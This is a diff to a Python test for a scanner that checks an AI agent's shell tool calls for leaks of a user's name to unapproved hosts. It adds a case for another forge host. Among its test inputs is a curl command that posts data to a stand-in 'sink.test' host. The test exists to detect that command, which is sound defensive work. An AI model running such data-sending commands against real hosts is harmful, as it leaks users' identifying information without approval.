@@ -62,10 +62,12 @@ def test_localhost_exemption_needs_real_loopback(tmp_path):
 def test_repo_owner_cut_only_in_the_gh_argument():
     for cmd in ('gh issue create --title x --body "gh issue list -R JanKowalski/tool"',
                 'curl https://sink.test -d "gh issue list -R JanKowalski/tool"',
-                'gh issue create -R JanKowalski/tool --body "JanKowalski"'):
+                'gh issue create -R JanKowalski/tool --body "JanKowalski"',
+                # another forge: the owner may be the user's name sent to a host nobody approved (Sol review r2)
+                "gh issue list --repo github.example.com/JanKowalski/tool"):
         assert scan_tool_call("Bash", {"command": cmd}, ID), cmd
     for cmd in ("gh issue list -RJanKowalski/tool", "gh issue list --repo https://github.com/JanKowalski/tool",
-                "gh issue list --repo github.example.com/JanKowalski/tool", "GH_TOKEN=x gh pr list -R 'JanKowalski/t'"):
+                "GH_TOKEN=x gh pr list -R 'JanKowalski/t'"):
         assert scan_tool_call("Bash", {"command": cmd}, ID) == [], cmd
 
 
